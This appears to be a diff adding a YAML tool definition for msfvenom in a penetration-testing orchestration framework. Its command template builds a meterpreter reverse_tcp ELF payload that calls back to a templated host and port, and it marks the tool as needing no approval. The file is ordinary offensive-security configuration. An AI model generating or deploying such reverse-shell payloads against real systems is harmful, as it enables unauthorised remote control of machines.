@@ -1,0 +1,31 @@
+tool_id: msfvenom
+version: "1.0.0"
+category: misc
+phase: exploitation
+risk_level: passive
+requires_approval: false
+default_timeout_s: 300
+cpu_limit: "2"
+memory_limit: "2Gi"
+seccomp_profile: runtime/default
+network_policy:
+  name: offline-no-egress
+  egress_allowlist: []
+  dns_resolvers: []
+image: "argus-kali-network:latest"
+command_template:
+  - "msfvenom"
+  - "-p"
+  - "linux/x64/meterpreter/reverse_tcp"
+  - "LHOST={host}"
+  - "LPORT={port}"
+  - "-f"
+  - "elf"
+  - "-o"
+  - "{out_dir}/msf_payload.elf"
+parse_strategy: text_lines
+evidence_artifacts:
+  - "/out/msf_payload.elf"
+cwe_hints: []
+owasp_wstg: []
+description: "msfvenom — standalone payload generator (plan §11 Exploit row): default command builds linux/x64/meterpreter/reverse_tcp for {host}:{port} as ELF into /out. Custom payloads/formats: exploitation adapter F2 msfvenom prefix or legacy argv path (free-form -p/-f). Offline generation, no target traffic, no approval. Author: Rapid7 (https://github.com/rapid7/metasploit-framework)."
